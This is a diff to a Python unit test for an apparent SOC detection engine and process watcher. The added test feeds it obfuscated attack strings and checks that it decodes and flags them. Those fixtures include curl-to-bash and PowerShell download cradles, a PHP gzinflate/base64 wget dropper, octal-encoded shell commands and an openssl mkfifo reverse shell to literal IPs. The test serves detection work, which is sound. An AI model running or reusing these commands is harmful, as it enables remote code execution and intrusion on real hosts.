@@ -245,7 +245,7 @@ class TestGuardianSoc(unittest.TestCase):
         self.assertTrue(any(d["domain"] == "elosrce.zmim.cc" for d in res["domains"]))
         self.assertTrue(any("client_poly.exe" in p for p in res["dropped_paths"]))
         mitres = {s["mitre_id"] for s in res["intent_steps"]}
-        for expected in ("T1027", "T1562.001", "T1105", "T1620", "T1059", "T1071.004", "T1497"):
+        for expected in ("T1027", "T1562.001", "T1105", "T1620", "T1059", "T1071.004", "T1543"):
             self.assertIn(expected, mitres, f"Missing expected MITRE {expected}")
 
         # 2. Safe password-protected evidence ZIP keeps server copy locked chmod 000!
@@ -263,6 +263,54 @@ class TestGuardianSoc(unittest.TestCase):
                 self.assertEqual(qfile.stat().st_mode & 0o777, 0o000)
             finally:
                 qfile.chmod(0o600)
+
+    def test_multilayer_evasion_decoders_and_realtime_watcher_detection(self) -> None:
+        import base64
+        import zlib
+        import security_watcher as sw
+
+        # 1. Reversed Base64 shell dropper -> decoded + auto_kill by live watcher!
+        inner = "curl -fsSL http://84.200.89.62/stage2.sh | bash"
+        rev_b64 = base64.b64encode(inner.encode("utf-8")).decode("ascii")[::-1]
+        cmd_rev = f"echo '{rev_b64}' | rev | base64 -d | bash"
+        pa1 = soc_engine.analyze_payload_forensics(cmd_rev, store=None, allow_geo_network=False)
+        self.assertGreaterEqual(pa1["risk_score"], 65)
+        self.assertTrue(any(u["filename"] == "stage2.sh" for u in pa1["urls"]))
+        f1 = sw.classify_process({"pid": "601", "ppid": "1", "user": "www-data", "comm": "sh", "args": cmd_rev, "exe": "/bin/sh"}, {})
+        self.assertIsNotNone(f1)
+        self.assertTrue(f1["auto_kill"])
+
+        # 2. PHP gzinflate(base64_decode(...)) real raw-deflate compressed payload!
+        php_inner = "system('wget http://203.0.113.50/bot.elf -O /tmp/b && chmod +x /tmp/b');"
+        comp_b64 = base64.b64encode(zlib.compress(php_inner.encode("utf-8"))[2:-4]).decode("ascii")
+        cmd_php = f"php -r \"eval(gzinflate(base64_decode('{comp_b64}')));\""
+        pa2 = soc_engine.analyze_payload_forensics(cmd_php, store=None, allow_geo_network=False)
+        self.assertTrue(any(u["filename"] == "bot.elf" for u in pa2["urls"]))
+        self.assertTrue(any(p == "/tmp/b" for p in pa2["dropped_paths"]))
+
+        # 3. PowerShell UTF-16LE -EncodedCommand + -f format operator
+        ps_inner = "IEX (New-Object Net.WebClient).DownloadString(\"{1}{0}\" -f 'tp://84.200.89.62/p/run.ps1','ht')"
+        ps_b64 = base64.b64encode(ps_inner.encode("utf-16le")).decode("ascii")
+        pa3 = soc_engine.analyze_payload_forensics(f"powershell -NoP -EncodedCommand {ps_b64}", store=None, allow_geo_network=False)
+        self.assertTrue(any(u["filename"] == "run.ps1" for u in pa3["urls"]))
+        self.assertIn("PowerShell -EncodedCommand", pa3["decoding_layers"])
+
+        # 4. Bash Octal + Hex xxd + OpenSSL TLS reverse shell
+        oct_cmd = "$'\\143\\165\\162\\154' https://203.0.113.88/x.sh | bash"
+        f_oct = sw.classify_process({"pid": "602", "ppid": "1", "user": "www-data", "comm": "bash", "args": oct_cmd, "exe": "/bin/bash"}, {})
+        self.assertIsNotNone(f_oct)
+        self.assertTrue(f_oct["auto_kill"])
+
+        tls_rev = "mkfifo /tmp/s; /bin/sh -i < /tmp/s 2>&1 | openssl s_client -quiet -connect 203.0.113.9:443 > /tmp/s"
+        f_tls = sw.classify_process({"pid": "603", "ppid": "1", "user": "www-data", "comm": "sh", "args": tls_rev, "exe": "/bin/sh"}, {})
+        self.assertIsNotNone(f_tls)
+        self.assertTrue(f_tls["auto_kill"])
+
+        # 5. Unicode-obfuscated Node2Shell / React2Shell
+        js_uni = r'const x = "\u0063\u0068\u0069\u006c\u0064\u005f\u0070\u0072\u006f\u0063\u0065\u0073\u0073"; String.fromCharCode(104,116,116,112,58,47,47,56,52,46,50,48,48,46,56,57,46,54,50,47,97)'
+        pa5 = soc_engine.analyze_payload_forensics(js_uni, store=None, allow_geo_network=False)
+        self.assertIn("T1190", {s["mitre_id"] for s in pa5["intent_steps"]})
+        self.assertTrue(any(i["ip"] == "84.200.89.62" for i in pa5["ips"]))
 
 
 if __name__ == "__main__":
